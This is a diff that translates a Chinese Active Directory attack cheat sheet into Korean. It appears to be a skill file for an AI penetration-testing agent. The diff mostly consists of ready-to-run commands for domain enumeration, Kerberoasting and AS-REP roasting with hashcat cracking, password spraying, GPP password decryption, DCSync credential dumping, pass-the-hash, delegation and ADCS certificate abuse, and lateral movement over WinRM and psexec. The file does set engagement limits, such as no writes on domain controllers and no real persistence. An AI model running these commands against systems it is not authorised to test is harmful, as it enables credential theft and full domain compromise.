@@ -1,65 +1,64 @@
 ---
 name: active-directory-attack
-description: 目标存在 Windows 域环境、拿到域账号或内网 SMB/WinRM 可达时调用——域枚举、Kerberoast/AS-REP、委派、ADCS、DCSync、BloodHound 路径与 Exchange 攻击面。
+description: "대상에 Windows 도메인 환경이 존재하거나 도메인 계정을 확보했거나 내부망에서 SMB/WinRM에 접근 가능할 때 호출 — 도메인 열거, Kerberoast/AS-REP, 위임, ADCS, DCSync, BloodHound 경로 및 Exchange 공격 표면."
 tags:
   cwe: [CWE-522, CWE-269, CWE-287]
   attack: [T1558.003, T1558.004, T1003.006, T1484, T1550.002]
   class: [active-directory, kerberos, domain, windows]
 ---
+# 도메인 침투 빠른 참조
 
-# 域渗透速查
+## 사전 준비
 
-## 前置
+- 도메인 계정 하나(낮은 권한이라도) 또는 이미 장악한 호스트; DC 주소와 DNS 확인(`nltest /dsgetdc:domain`).
+- 모든 hash/티켓은 **전문을 fact에 기록**(출처 호스트, 서비스, 만료 시간 포함).
 
-- 一个域账号（哪怕低权）或一台已控主机；确认 DC 地址与 DNS（`nltest /dsgetdc:domain`）。
-- 所有 hash/票据**全文落 fact**（含来源主机、服务、到期时间）。
+## 열거(저소음 우선)
 
-## 枚举（低噪声优先）
+- 무자격 증명: `nxc smb <dc>`(버전/도메인 정보), `nxc ldap <dc> -u '' -p ''`(익명);
+- 자격 증명 있음: `nxc smb <dc> -u user -p pass --users --groups --shares`;
+- 도메인 정보: `net user /domain`, `net group "Domain Admins" /domain`, `Get-ADUser -Filter *`;
+- BloodHound: SharpHound 수집(`-c All`) → Domain Admins까지 최단 경로 분석;
+- 공유 열거: `nxc smb <host> -u user -p pass --shares`, SYSVOL/NETLOGON의 GPP 중점.
 
-- 无凭据：`nxc smb <dc>`（版本/域信息）、`nxc ldap <dc> -u '' -p ''`（匿名）；
-- 有凭据：`nxc smb <dc> -u user -p pass --users --groups --shares`；
-- 域信息：`net user /domain`、`net group "Domain Admins" /domain`、`Get-ADUser -Filter *`；
-- BloodHound：SharpHound 采集（`-c All`）→ 分析最短路径到 Domain Admins；
-- 共享枚举：`nxc smb <host> -u user -p pass --shares`，重点 SYSVOL/NETLOGON 的 GPP。
+## 자격 증명 공격
 
-## 凭据攻击
-
-| 手法 | 命令 | 说明 |
+| 기법 | 명령 | 설명 |
 |---|---|---|
-| Kerberoast | `impacket-GetUserSPNs dom/user:pass -dc-ip dc -request` | 拿到 SPN 账号 TGS → `hashcat -m 13100` |
-| AS-REP | `impacket-GetNPUsers dom/ -usersfile users.txt -no-pass -format hashcat` | 无需预认证账号 → `hashcat -m 18200` |
-| 密码喷洒 | `nxc smb <dc> -u users.txt -p 'Spring2026!' --continue-on-success` | 先查锁定策略，控制在 2-3 次 |
-| GPP | `gpp-decrypt <cpassword>` | SYSVOL 里的 Groups.xml |
-| DCSync | `impacket-secretsdump dom/admin:pass@dc` | 需复制目录权限 |
-| PtH | `impacket-wmiexec -hashes :<ntlm> user@host` | 无明文时横向 |
+| Kerberoast | `impacket-GetUserSPNs dom/user:pass -dc-ip dc -request` | SPN 계정의 TGS 획득 → `hashcat -m 13100` |
+| AS-REP | `impacket-GetNPUsers dom/ -usersfile users.txt -no-pass -format hashcat` | 사전 인증이 필요 없는 계정 → `hashcat -m 18200` |
+| 비밀번호 스프레이 | `nxc smb <dc> -u users.txt -p 'Spring2026!' --continue-on-success` | 먼저 잠금 정책 확인, 2-3회로 제한 |
+| GPP | `gpp-decrypt <cpassword>` | SYSVOL의 Groups.xml |
+| DCSync | `impacket-secretsdump dom/admin:pass@dc` | 디렉터리 복제 권한 필요 |
+| PtH | `impacket-wmiexec -hashes :<ntlm> user@host` | 평문 없을 때 횡적 이동 |
 
-## 委派
+## 위임
 
-- 非约束委派：`impacket-findDelegation dom/user:pass -dc-ip dc`；
-- 约束委派 → 利用 S4U（`impacket-getST -spn cifs/host -impersonate administrator`）；
-- RBCD：写 `msDS-AllowedToActOnBehalfOfOtherIdentity` 后走 S4U。
+- 비제약 위임: `impacket-findDelegation dom/user:pass -dc-ip dc`;
+- 제약 위임 → S4U 악용 (`impacket-getST -spn cifs/host -impersonate administrator`);
+- RBCD: `msDS-AllowedToActOnBehalfOfOtherIdentity`를 기록한 뒤 S4U 사용.
 
-## ADCS（证书服务）
+## ADCS(인증서 서비스)
 
-- `certipy find -u user@dom -p pass -dc-ip dc -vulnerable`；
-- ESC1：模板允许请求者指定 SAN + 客户端认证 → 申请管理员证书；
-- ESC8：HTTP relay → `certipy relay`；
-- 拿到证书：`certipy auth -pfx admin.pfx` 换 TGT。
+- `certipy find -u user@dom -p pass -dc-ip dc -vulnerable`;
+- ESC1: 템플릿이 요청자가 SAN을 지정하도록 허용 + 클라이언트 인증 → 관리자 인증서 요청;
+- ESC8: HTTP 릴레이 → `certipy relay`;
+- 인증서 획득: `certipy auth -pfx admin.pfx`로 TGT 교환.
 
-## Exchange / 邮件
+## Exchange / 메일
 
-- `/autodiscover/autodiscover.xml`、`/owa/`、`/ecp/`、`/mapi/` 指纹；
-- ProxyLogon/ProxyShell 类漏洞只做**版本+行为**双重验证，不直接打利用链；
-- 邮箱枚举走 OWA/EWS 的认证差异（注意锁定）。
+- `/autodiscover/autodiscover.xml`, `/owa/`, `/ecp/`, `/mapi/` 핑거프린트;
+- ProxyLogon/ProxyShell 계열 취약점은 **버전+동작** 이중 검증만 수행하고, 익스플로잇 체인을 직접 공격하지 않음;
+- 사서함 열거는 OWA/EWS의 인증 차이를 이용(잠금 주의).
 
-## 横向与持久化（演示级）
+## 횡적 이동과 지속성(데모 수준)
 
-- WinRM：`nxc winrm <host> -u user -p pass -x whoami`；
-- SMB exec：`impacket-psexec/smbexec`；
-- 持久化只落 fact 说明可行（计划任务/服务注册），**不实际部署**。
+- WinRM: `nxc winrm <host> -u user -p pass -x whoami`;
+- SMB exec: `impacket-psexec/smbexec`;
+- 지속성은 fact에 실행 가능함만 기록(예약 작업/서비스 등록), **실제 배포는 하지 않음**.
 
-## 证据与边界
+## 증거와 경계
 
-- 每条路径记录：起点主机/账号 → 手法 → 终点权限，形成可复核的链；
-- 域控上**不做任何写操作**；DCSync 只导出必要账号 hash（最小集）；
-- 触发锁定前停手（账号被锁会打草惊蛇），写入 fact 供决策。
+- 각 경로 기록: 시작 호스트/계정 → 기법 → 최종 권한, 검토 가능한 체인 형성;
+- 도메인 컨트롤러에서는 **어떤 쓰기 작업도 하지 않음**; DCSync는 필요한 계정 hash만 내보냄(최소 집합);
+- 잠금이 발생하기 전에 중단(계정이 잠기면 상대가 눈치챌 수 있음), 의사결정을 위해 fact에 기록.
